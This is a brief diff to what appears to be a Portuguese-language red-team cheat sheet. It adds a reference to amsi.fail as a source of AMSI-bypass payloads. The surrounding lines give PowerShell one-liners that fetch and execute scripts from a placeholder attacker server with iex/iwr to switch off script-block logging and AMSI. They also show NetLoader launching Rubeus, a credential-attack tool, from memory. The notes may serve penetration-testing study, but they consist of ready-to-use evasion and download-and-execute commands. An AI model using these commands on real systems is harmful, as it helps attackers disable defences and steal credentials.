@@ -48,6 +48,7 @@ RunWithRegistryNonAdmin.bat
 RunWithPathAsAdmin.bat
 # desligar o log de script block e o AMSI de dentro de uma sessão
 iex (iwr -UseBasicParsing http://<seu servidor>/sblog.txt)
+# o conteúdo do amsi.txt pode ser gerado em https://amsi.fail (capítulo 12)
 iex (iwr -UseBasicParsing http://<seu servidor>/amsi.txt)
 # lançar um binário .NET da memória: do disco ou de um servidor web
 NetLoader.exe --path <pasta>\Rubeus.exe --args <argumentos>
